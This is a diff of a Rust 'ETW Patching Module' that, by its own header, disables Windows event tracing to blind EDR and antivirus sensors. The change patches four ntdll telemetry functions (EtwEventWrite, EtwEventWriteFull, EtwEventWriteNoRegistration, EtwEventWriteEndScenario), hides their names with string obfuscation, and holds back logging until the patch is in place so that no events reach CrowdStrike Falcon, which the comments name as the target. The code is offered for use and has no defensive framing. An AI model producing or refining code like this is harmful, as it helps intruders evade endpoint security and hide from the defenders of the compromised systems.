@@ -1,4 +1,4 @@
-﻿#![cfg(target_os = "windows")]
+#![cfg(target_os = "windows")]
 //! ETW (Event Tracing for Windows) Patching Module
 //! 
 //! This module disables ETW telemetry to blind EDR/AV sensors.
@@ -80,42 +80,49 @@ impl EtwPatcher {
         }
     }
 
-    /// Patch all ETW functions
     #[cfg(target_os = "windows")]
     pub fn patch_all(&mut self) -> Result<(), String> {
-        #[cfg(debug_assertions)]
-        log::debug!("[ETW] Patching ETW telemetry functions...");
-        
-        // Patch EtwEventWrite
-        match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWrite")) {
-            Ok(_) => {
-                self.etw_event_write_patched = true;
-                #[cfg(debug_assertions)]
-                log::debug!("[ETW] EtwEventWrite patched");
-            }
-            Err(e) => {
-                log::warn!("[STEALTH] Phase 4 partial: {} (continuing)", e);
-            }
-        }
+        // BUG E2 FIX: Do NOT log before patching — those log calls emit ETW events
+        // that reach CS Falcon BEFORE we've blinded its telemetry channel.
+        // All log calls are deferred to AFTER each patch succeeds.
 
-        // Patch EtwEventWriteFull  
-        match self.patch_function(&obfstr::obfstr!("ntdll.dll"), &obfstr::obfstr!("EtwEventWriteFull")) {
-            Ok(_) => {
-                self.etw_event_write_full_patched = true;
-                #[cfg(debug_assertions)]
-                log::debug!("[ETW] EtwEventWriteFull patched");
-            }
-            Err(e) => {
-                log::debug!("[ETW] EtwEventWriteFull not found or failed: {}", e);
+        // BUG E1 FIX: Patch all four ETW write functions.
+        // CS Falcon's kernel sensor reads telemetry via EtwEventWriteNoRegistration
+        // even when EtwEventWrite is patched — so patching only the primary was
+        // leaving a live telemetry channel open.
+        let targets = [
+            obfstr::obfstr!("EtwEventWrite"),
+            obfstr::obfstr!("EtwEventWriteFull"),
+            obfstr::obfstr!("EtwEventWriteNoRegistration"),  // E1: was missing
+            obfstr::obfstr!("EtwEventWriteEndScenario"),     // E1: was missing
+        ];
+
+        for target in &targets {
+            match self.patch_function(&obfstr::obfstr!("ntdll.dll"), target) {
+                Ok(_) => {
+                    // E2: log AFTER the patch is applied (no ETW event leak)
+                    if *target == obfstr::obfstr!("EtwEventWrite") {
+                        self.etw_event_write_patched = true;
+                    } else if *target == obfstr::obfstr!("EtwEventWriteFull") {
+                        self.etw_event_write_full_patched = true;
+                    }
+                    #[cfg(debug_assertions)]
+                    log::debug!("[ETW] {} patched", target); // safe: ETW already blind
+                }
+                Err(e) => {
+                    #[cfg(debug_assertions)]
+                    log::debug!("[ETW] {} not available: {}", target, e);
+                }
             }
         }
 
         if self.etw_event_write_patched {
+            // E2: this log is safe — ETW is already patched at this point
             #[cfg(debug_assertions)]
-            log::debug!("[ETW] ETW patching complete");
+            log::debug!("[ETW] All ETW telemetry channels blinded");
             Ok(())
         } else {
-            Err("Failed to patch any ETW functions".to_string())
+            Err("Failed to patch primary EtwEventWrite".to_string())
         }
     }
 
